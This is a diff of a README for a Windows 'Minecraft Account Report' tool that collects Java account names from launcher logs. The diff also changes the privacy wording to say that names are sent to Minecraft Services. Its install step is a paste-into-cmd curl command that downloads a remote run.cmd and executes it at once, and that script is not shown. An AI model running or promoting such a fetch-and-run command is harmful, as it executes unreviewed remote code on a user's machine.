@@ -1,15 +1,13 @@
-# Local Account Report
+# Minecraft Account Report
 
-Windows PowerShell tool that saves a timestamped, read-only account report in Downloads and prints its path. Run it on your own Windows profile.
+Reports Minecraft Java names found in retained startup logs. The report is saved as a read-only log in Downloads.
 
-## Run
-
-Paste this into Windows Command Prompt (`cmd.exe`):
+Paste into Windows Command Prompt:
 
 ```cmd
-curl -fsSLo run.cmd https://raw.githubusercontent.com/raincakecat/local-account-report/main/run.cmd && run.cmd
+curl -fsSLo "%TEMP%\account-report-run.cmd" https://raw.githubusercontent.com/raincakecat/local-account-report/main/run.cmd && call "%TEMP%\account-report-run.cmd"
 ```
 
-Minecraft Java names come from retained launch entries in the default Minecraft log folder, Lunar Client profiles, and standard CurseForge Minecraft instances. For Discord, place existing Discord data-package ZIPs in a folder named `discord-exports` in Downloads or under the directory you run the command from. The report includes only the Discord ID from each supported export. Without an export it reports that Discord history is unavailable.
+The scan checks the default Minecraft Java log folder, Lunar Client profiles, and standard CurseForge instances. It sends only the discovered names to Minecraft Services to check current registrations. The report lists current names, names with no current profile, and names whose lookup could not be completed.
 
-The script runs locally and sends no report data. Records can be incomplete. The report is not proof of account ownership, and Windows' read-only attribute can be removed by the file owner.
+For a local-only run, download AccountReport.ps1 from this repository, then run it in PowerShell with `-Offline`. Use `-MinecraftDirectory` to point at a custom game directory. The report reflects retained logs and does not verify who owns an account or when they last played.
